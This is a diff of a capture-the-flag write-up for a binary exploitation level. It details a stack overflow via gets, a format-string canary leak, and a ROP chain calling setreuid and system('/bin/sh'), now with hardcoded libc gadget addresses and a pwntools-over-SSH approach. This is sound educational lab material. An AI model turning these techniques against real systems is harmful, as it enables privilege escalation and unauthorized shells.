@@ -49,7 +49,7 @@ Since `gets` overflows **at that moment**, the later `create_session`, password 
 [ret] (alignment, if needed)
 setreuid(1027, 1027) ; pop rdi; &"/bin/sh" ; system
 ```
-`setreuid`/`system` via `nm -D`, gadgets via executable-segment search. The real stack has room, so `system` is the answer (dodges execve's missing-`pop rdx` problem). `movaps` alignment auto-tried via `ALIGNS=[1,0,2]` (0 this time).
+Addresses **hardcoded** (ASLR off): `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`. The real stack has room, so `system` is the answer (dodges execve's missing-`pop rdx` problem). Alignment is **0 rets** (hardcoded).
 
 ---
 
@@ -82,7 +82,7 @@ uid=1027(flag10) gid=1013(level10) ...
 ===DONE===
 ```
 
-> Same subprocess + reader-thread implementation as level09. **Only the constants differ**: `fgets` limit (0x40→0x20), canary index (`%15$p`→`%11$p`), padding (136→72), UID (1026→1027).
+> Same **pwntools + SSH, single-shot** implementation as level09. **Only the constants differ**: `fgets` limit (0x40→0x20), canary index (`%15$p`→`%11$p`), padding (136→72), UID (1026→1027).
 
 ---
 
